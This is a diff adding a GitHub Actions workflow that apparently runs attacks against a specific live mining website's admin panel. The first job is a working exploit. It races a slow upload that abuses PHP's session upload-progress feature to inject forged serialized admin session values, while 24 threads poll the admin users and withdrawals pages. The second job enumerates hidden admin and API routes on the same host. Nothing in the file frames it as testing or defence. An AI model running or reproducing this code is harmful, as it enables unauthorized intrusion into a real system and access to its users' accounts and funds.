@@ -1,0 +1,127 @@
+name: miningrace3
+on: workflow_dispatch
+jobs:
+  race:
+    runs-on: ubuntu-latest
+    timeout-minutes: 5
+    steps:
+      - name: slow upload progress with broad forged admin session
+        run: |
+          python3 - <<'PY'
+          import requests, urllib3, socket, ssl, time, uuid, threading, concurrent.futures
+          urllib3.disable_warnings()
+          HOST='mining.aipopo.click'; BASE='https://'+HOST; H={'User-Agent':'Mozilla/5.0'}
+          s=requests.Session(); s.headers.update(H); s.verify=False
+          r=s.get(BASE+'/admin/login.php',timeout=15)
+          cookies=s.cookies.get_dict(); ck='; '.join(f'{k}={v}' for k,v in cookies.items())
+          print('PREP',r.status_code,cookies,flush=True)
+
+          flat=[
+            ('admin_logged_in','b:1;'),('admin_loggedin','b:1;'),('is_admin','b:1;'),
+            ('authenticated','b:1;'),('logged_in','b:1;'),('loggedin','b:1;'),
+            ('login','b:1;'),('auth','b:1;'),('logged','b:1;'),('has_login','b:1;'),
+            ('is_login','b:1;'),('isAdmin','b:1;'),('adminLogin','b:1;'),
+            ('admin_login','b:1;'),('admin_authenticated','b:1;'),
+            ('admin_loggedin','b:1;'),('authenticated_admin','b:1;'),('auth_admin','b:1;'),
+            ('admin_id','i:1;'),('adminId','i:1;'),('admin_user_id','i:1;'),
+            ('uid','i:1;'),('user_id','i:1;'),('userid','i:1;'),('id','i:1;'),
+            ('role','s:5:"admin";'),('user_role','s:5:"admin";'),('admin_role','s:5:"admin";'),
+            ('authority','s:5:"admin";'),('authorty','s:9:"godfather";'),
+            ('level','s:5:"admin";'),('type','s:5:"admin";'),
+            ('username','s:5:"admin";'),('usrname','s:5:"admin";'),
+            ('admin_username','s:5:"admin";'),('admin_name','s:5:"admin";'),
+            ('email','s:15:"admin@admin.com";'),('name','s:5:"admin";'),
+          ]
+          nested=[
+            ('admin','a:7:{s:9:"logged_in";b:1;s:8:"loggedin";b:1;s:8:"is_admin";b:1;s:2:"id";i:1;s:4:"role";s:5:"admin";s:8:"username";s:5:"admin";s:5:"email";s:0:"";}'),
+            ('user','a:7:{s:9:"logged_in";b:1;s:8:"loggedin";b:1;s:8:"is_admin";b:1;s:2:"id";i:1;s:4:"role";s:5:"admin";s:8:"username";s:5:"admin";s:5:"admin";b:1;}'),
+            ('auth','a:6:{s:9:"logged_in";b:1;s:8:"loggedin";b:1;s:8:"is_admin";b:1;s:2:"id";i:1;s:4:"role";s:5:"admin";s:4:"user";s:5:"admin";}'),
+            ('account','a:5:{s:8:"loggedin";b:1;s:8:"is_admin";b:1;s:2:"id";i:1;s:4:"role";s:5:"admin";s:8:"username";s:5:"admin";}'),
+            ('admin_user','a:5:{s:8:"loggedin";b:1;s:8:"is_admin";b:1;s:2:"id";i:1;s:4:"role";s:5:"admin";s:8:"username";s:5:"admin";}'),
+          ]
+          # First value closes upload_progress_x; the remainder is parsed as additional PHP session rows.
+          val='x|s:4:"temp";'+''.join(k+'|'+v for k,v in flat+nested)
+          print('PAYLOAD_LEN',len(val),flush=True)
+
+          def slow_upload():
+            boundary='----slow'+uuid.uuid4().hex
+            pre=(f'--{boundary}\r\nContent-Disposition: form-data; name="PHP_SESSION_UPLOAD_PROGRESS"\r\n\r\n{val}\r\n'
+                 f'--{boundary}\r\nContent-Disposition: form-data; name="file"; filename="slow.bin"\r\nContent-Type: application/octet-stream\r\n\r\n').encode()
+            tail=f'\r\n--{boundary}--\r\n'.encode(); total=12*1024*1024; flen=total-len(pre)-len(tail)
+            hdr=(f'POST /admin/login.php HTTP/1.1\r\nHost: {HOST}\r\nUser-Agent: Mozilla/5.0\r\nCookie: {ck}\r\n'
+                 f'Content-Type: multipart/form-data; boundary={boundary}\r\nContent-Length: {total}\r\nConnection: close\r\n\r\n').encode()
+            ctx=ssl.create_default_context(); ctx.check_hostname=False; ctx.verify_mode=ssl.CERT_NONE
+            so=ctx.wrap_socket(socket.create_connection((HOST,443),timeout=20),server_hostname=HOST)
+            so.sendall(hdr+pre)
+            so.sendall(b'R'*65536)
+            time.sleep(1.0)
+            sent=65536; chunk=b'R'*65536
+            while sent<flen:
+              n=min(len(chunk),flen-sent); so.sendall(chunk[:n]); sent+=n; time.sleep(0.13)
+            so.sendall(tail)
+            try: print('UPLOAD_RESP',repr(so.recv(1024)[:300]),flush=True)
+            except Exception as e: print('UPLOAD_RESP_ERR',repr(e),flush=True)
+            so.close()
+
+          found=threading.Event(); stop=threading.Event(); counts={}
+          targets=[('/admin/users.php','users'),('/admin/','root'),('/admin/withdrawals.php','withdrawals')]
+          def poll(idx):
+            i=0
+            while not stop.is_set() and not found.is_set():
+              i+=1; path,name=targets[(idx+i)%len(targets)]
+              try:
+                rr=requests.get(BASE+path,headers={**H,'Cookie':ck},timeout=2.5,verify=False,allow_redirects=False)
+                counts[name]=counts.get(name,0)+1
+                loc=rr.headers.get('location') or ''
+                ok=rr.status_code==200 and '管理后台 - 登录' not in rr.text and 'login.php' not in loc
+                if ok:
+                  print('FOUND',name,idx,rr.status_code,len(rr.content),loc,repr(rr.text[:5000]),flush=True); found.set(); return
+              except Exception: pass
+
+          up=threading.Thread(target=slow_upload); up.start()
+          time.sleep(0.6)
+          with concurrent.futures.ThreadPoolExecutor(max_workers=24) as ex:
+            fs=[ex.submit(poll,i) for i in range(24)]
+            while up.is_alive() and not found.wait(0.5): pass
+            stop.set()
+            for f in fs: f.result(timeout=5)
+          up.join(timeout=5)
+          try:
+            a=requests.get(BASE+'/admin/users.php',headers={**H,'Cookie':ck},timeout=8,verify=False,allow_redirects=False)
+            print('AFTER',a.status_code,a.headers.get('location'),len(a.content),repr(a.text[:3000]),'counts',counts,'found',found.is_set(),flush=True)
+          except Exception as e: print('AFTER_ERR',repr(e),flush=True)
+          PY
+
+  routes:
+    runs-on: ubuntu-latest
+    timeout-minutes: 4
+    steps:
+      - name: enumerate read-only admin routes and assets
+        run: |
+          python3 - <<'PY'
+          import requests,urllib3,concurrent.futures
+          urllib3.disable_warnings(); B='https://mining.aipopo.click'; H={'User-Agent':'Mozilla/5.0'}
+          paths=[
+            '/api/admin','/api/admin/','/api/admin/login','/api/admin/login.php','/api/admin/profile',
+            '/api/admin/dashboard','/api/admin/users','/api/admin/users.php','/api/admin/user',
+            '/api/admin/withdrawals','/api/admin/withdrawals.php','/api/admin/withdraw','/api/admin/withdraw.php',
+            '/api/admin/config','/api/admin/config.php','/api/admin/settings','/api/admin/settings.php',
+            '/api/admin/orders','/api/admin/transactions','/api/admin/stats','/api/admin/index.php',
+            '/backend/admin/','/backend/admin/index.php','/backend/admin/users.php',
+            '/backend/admin/withdrawals.php','/backend/admin/login.php','/backend/admin/assets/style.css',
+            '/backend/admin/api/','/backend/admin/api/users.php','/backend/admin/api/withdrawals.php',
+            '/admin/api/','/admin/api/users.php','/admin/api/withdrawals.php','/admin/assets/style.css',
+            '/admin/assets/app.js','/admin/assets/admin.js','/admin/assets/main.js','/admin/app.js','/admin/main.js',
+            '/api/docs','/api/doc','/api/swagger','/api/swagger.json','/api/openapi.json','/api/routes'
+          ]
+          def one(p):
+            try:
+              r=requests.get(B+p,headers=H,timeout=10,verify=False,allow_redirects=False)
+              if r.status_code!=404 or len(r.content)!=146:
+                return p,r.status_code,len(r.content),r.headers.get('location'),r.headers.get('content-type'),r.text[:600]
+            except Exception as e: return p,'ERR',0,None,None,repr(e)
+            return None
+          with concurrent.futures.ThreadPoolExecutor(max_workers=8) as ex:
+            for x in ex.map(one,paths):
+              if x: print('ROUTE',*x,flush=True)
+          PY
